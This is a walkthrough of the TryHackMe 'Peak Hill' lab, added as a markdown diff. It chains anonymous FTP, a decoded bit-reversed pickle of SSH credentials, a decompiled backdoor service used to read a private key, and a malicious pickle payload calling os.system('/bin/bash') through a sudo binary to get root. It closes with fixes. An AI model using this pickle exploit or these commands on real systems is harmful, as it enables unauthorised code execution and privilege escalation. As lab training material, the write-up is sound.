@@ -1,0 +1,219 @@
+---
+title: 'Peak Hill'
+description: "A walkthrough of TryHackMe's Peak Hill — a bit-reversed pickled credential leak over anonymous FTP unlocks SSH, a decompiled .pyc backdoor with hardcoded creds leaks a second SSH key, and a sudo binary that unpickles attacker input hands over root."
+date: 2026-07-19
+platform: tryhackme
+room: 'Peak Hill'
+roomUrl: 'https://tryhackme.com/room/peakhill'
+difficulty: medium
+tags:
+  - 'ftp'
+  - 'python'
+  - 'linux'
+  - 'privesc'
+  - 'sudo'
+  - 'reverse-engineering'
+  - 'deserialization'
+vulnClasses:
+  - 'security through obscurity'
+  - 'hardcoded credentials'
+  - 'authenticated remote code execution'
+  - 'insecure deserialization'
+translation: done
+draft: false
+---
+
+## **Peak Hill — A Reversed Pickle, a Decompiled Backdoor, and a Second Pickle to Root**
+
+_A walkthrough of TryHackMe's "Peak Hill" room. An anonymous FTP share hides a credential file obfuscated as a bit-reversed, pickled byte string; decoding it hands over an SSH login. From there, a root-owned compiled Python file decompiles into a backdoor service with hardcoded credentials and unrestricted command execution, which leaks an unencrypted SSH private key for a second user. That user's only sudo rule runs a custom binary that unpickles attacker-supplied input as root — a textbook pickle deserialization exploit finishes the box._
+
+> Peak Hill is an authorized training room on TryHackMe; every step below was performed against a legal practice target. Flags and the literal secret values are redacted. Values shown as `<redacted>` are real on the box but withheld here.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Anonymous FTP leaks `.creds`, a bit-reversed binary string holding a **pickled, serialized credential pair** → unpickling it (after undoing the bit reversal) recovers SSH credentials for `gherkin` → `gherkin`'s home holds a root-owned `cmd_service.pyc`; decompiling it with `uncompyle6` reveals a custom TCP backdoor on port 7321 with **hardcoded credentials** (stored as big integers via `Crypto.Util.number`) that runs **any shell command** once authenticated → logging in to that service and cating around turns up dill's **unencrypted SSH private key**, reachable through the backdoor → SSH in as `dill` (flag 1) → `dill`'s only `sudo` rule runs a custom root binary that expects **base64-encoded pickle input** — craft a pickle whose `__reduce__` calls `os.system('/bin/bash')`, base64-encode it, and root unpickles its own shell (flag 2/root).
+
+Three unrelated-looking obfuscation tricks — reversed bits, a decompiled binary, and a second pickle — chain into full compromise with no actual cryptographic break anywhere.
+
+</Callout>
+
+### **The target**
+
+```text
+export IP=<target-ip>
+```
+
+```text
+21/tcp    open  ftp      vsftpd 3.0.3   (anonymous login allowed)
+22/tcp    open  ssh      OpenSSH 7.2p2 Ubuntu
+7321/tcp  open  unknown  (custom TCP service, unfingerprinted by nmap)
+```
+
+Anonymous FTP is the obvious starting point, and a port nmap can't fingerprint is always worth a manual look later.
+
+### **The vulnerability: three layers of "this isn't encryption, it's just encoding"**
+
+Nothing here is a cryptographic break. Each stage is a reversible transform — bit order, compiled bytecode, or a serialization format — that the room's author mistook for protection:
+
+<Callout type="insight">
+
+- **`.creds`** is a Python `pickle` of `(key, char)` tuples, turned into a binary string with the **bit order reversed**. Reverse the bits back, repack into bytes, `pickle.loads()` it, and the credential pair falls out character by character.
+- **`cmd_service.pyc`** is just compiled Python bytecode. `uncompyle6` turns it straight back into readable source — "compiled" is not "secret."
+- **The final privesc binary** expects a base64-encoded `pickle` blob. `pickle.loads()` on attacker-controlled bytes is arbitrary code execution by design: a crafted object's `__reduce__` method runs whatever callable you name.
+
+</Callout>
+
+### **Step 1 — anonymous FTP: pull** **`.creds`** **and decode it**
+
+```text
+ftp -A $IP
+# Name: anonymous / Password: <blank>
+ftp> get .creds
+ftp> get test.txt
+```
+
+`.creds` is a long string of `0`/`1` characters — not plaintext binary-encoded ASCII, because a straight 8-bit-at-a-time decode produces garbage. The fix is to reverse the **whole bit string** first, then chunk it into bytes and feed it to `pickle.loads()`:
+
+```text
+# decode_pickle.py (core idea)
+raw = open(".creds").read().strip()
+reversed_bits = raw[::-1]
+data = bytearray(int(reversed_bits[i:i+8], 2) for i in range(0, len(reversed_bits), 8))
+credentials = pickle.loads(bytes(data))   # -> [('ssh_user0','g'), ('ssh_pass0','p'), ...]
+```
+
+Reassembling the `ssh_userN` / `ssh_passN` tuples by index gives a full username and password:
+
+```text
+[+] Username: gherkin
+[+] Password: <redacted>
+```
+
+### **Step 2 — SSH as** **`gherkin`\*\***, recover a hardcoded-credential backdoor\*\*
+
+```text
+ssh gherkin@$IP
+```
+
+`gherkin`'s home directory holds exactly one interesting file: a **root-owned** `cmd_service.pyc`. Compiled `.pyc` files decompile cleanly with `uncompyle6`:
+
+```text
+scp gherkin@$IP:/home/gherkin/cmd_service.pyc .
+uncompyle6 cmd_service.pyc > cmd_service.py
+```
+
+The decompiled source is a tiny `socketserver`-based service listening on port 7321. It checks a username and password — both stored as **big integers**, decoded at runtime with `Crypto.Util.number.long_to_bytes`:
+
+```text
+username = long_to_bytes(1684630636)
+password = long_to_bytes(2457564920124666544827225107428488864802762356)
+```
+
+```text
+python3 -c "from Crypto.Util.number import long_to_bytes; print(long_to_bytes(1684630636))"
+# b'dill'
+```
+
+Once authenticated, the service runs **whatever shell command the client sends**, unfiltered:
+
+```text
+command = self.receive(b'Cmd: ')
+p = subprocess.Popen(command, shell=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
+self.send(p.stdout.read())
+```
+
+An outbound reverse shell from this service times out — egress is firewalled — but blind command execution is still enough to read files. Catting `dill`'s SSH key through the `Cmd:` prompt returns a full, **unencrypted private key**:
+
+```text
+nc 127.0.0.1 7321
+# Username: dill
+# Password: <redacted>
+Cmd: cat /home/dill/.ssh/id_rsa
+-----BEGIN OPENSSH PRIVATE KEY-----
+...
+```
+
+### **Step 3 — SSH as** **`dill`** **with the leaked key (flag 1)**
+
+```text
+chmod 600 id_rsa
+ssh -i id_rsa dill@$IP
+dill@ubuntu-xenial:~$ cat user.txt
+THM{<redacted>}
+```
+
+### **Step 4 — a second pickle, this time as root**
+
+```text
+dill@ubuntu-xenial:~$ sudo -l
+User dill may run the following commands on ubuntu-xenial:
+    (ALL : ALL) NOPASSWD: /opt/peak_hill_farm/peak_hill_farm
+```
+
+The binary itself isn't readable, but running it shows what it wants:
+
+```text
+sudo -u root /opt/peak_hill_farm/peak_hill_farm
+# Peak Hill Farm 1.0 - Grow something on the Peak Hill Farm!
+# to grow: <base64 input expected>
+```
+
+<Callout type="insight">
+
+"To grow" is `pickle.loads()` on whatever you base64-decode to. Any object with a `__reduce__` method that returns `(callable, args)` gets that callable invoked with those args when it's unpickled — Python's pickle format was never meant to be fed untrusted input, and this binary feeds it attacker input **as root**.
+
+</Callout>
+
+```text
+# evil_pickle.py
+import pickle, os, base64
+
+class EvilPickle(object):
+    def __reduce__(self):
+        return (os.system, ('/bin/bash',))
+
+print(base64.b64encode(pickle.dumps(EvilPickle())))
+```
+
+```text
+sudo -u root /opt/peak_hill_farm/peak_hill_farm
+# to grow: <base64 payload from evil_pickle.py>
+root@ubuntu-xenial:/opt/peak_hill_farm# cat /root/root.txt
+THM{<redacted>}
+```
+
+Anonymous FTP → reversed-bit pickle → decompiled backdoor with hardcoded creds → leaked SSH key → a second, root-run pickle. Not one cryptographic primitive was actually broken.
+
+### **Impact**
+
+<Callout type="critical">
+
+**Critical — CVSS 3.1 9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Every stage after the initial anonymous FTP read is deterministic and scriptable:
+
+- **Full, unauthenticated path to root** starting from an anonymous FTP account.
+- **A hardcoded-credential backdoor service** granting arbitrary command execution to anyone who decodes two integers.
+- **Unpickling untrusted/attacker-shaped input as root** turns a "grow a plant" novelty binary into an instant root shell.
+
+</Callout>
+
+### **Recommended fix**
+
+<Callout type="fix">
+
+1. **Never roll your own "encryption" from encoding tricks.** Bit-reversal and serialization are not confidentiality controls — if it needs to stay secret, encrypt it with a real algorithm and a real, non-hardcoded key.
+2. **Don't hardcode credentials, even as obfuscated integers, in code that ships to users.** Decompiling a `.pyc` is trivial; the backdoor service itself (arbitrary `subprocess.Popen(cmd, shell=True)` for any authenticated client) should not exist at all.
+3. **Never call** **`pickle.loads()`** **on attacker-controlled input**, especially not from a `sudo` binary running as root. Use a safe, data-only format (JSON) for anything crossing a trust boundary.
+
+</Callout>
+
+### **Takeaways**
+
+- **Encoding is not encryption.** Reversed bits, base64, and "compiled" bytecode all reverse cleanly with the right one-liner.
+- **A** **`.pyc`** **is not a secret.** If a file reaches disk as compiled Python, assume the source is one `uncompyle6` run away.
+- **Pickle deserialization is RCE by design**, not a bug to patch — the fix is to never unpickle data you didn't create yourself, especially not as root.
+
+Thanks for reading. Peak Hill strings together three different "obfuscation, not protection" mistakes — and none of them needed to be broken cryptographically to reach root.
